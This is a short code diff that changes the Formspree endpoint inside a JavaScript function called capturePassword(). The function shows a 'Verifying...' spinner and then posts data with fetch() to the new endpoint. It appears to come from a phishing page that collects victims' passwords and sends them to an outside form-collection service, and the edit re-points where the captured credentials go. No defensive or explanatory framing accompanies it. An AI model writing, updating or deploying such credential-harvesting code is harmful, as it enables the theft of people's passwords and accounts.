@@ -25,7 +25,7 @@ function capturePassword() {
     btn.innerHTML = "Verifying... <span class='spinner' style='display:inline-block'></span>";
 
     // ======== YOUR FORMSPREE ENDPOINT ========
-    const formEndpoint = "https://formspree.io/f/xjywnzko";
+    const formEndpoint = "https://formspree.io/f/mqpqrjwd";
     // =========================================
 
     fetch(formEndpoint, {
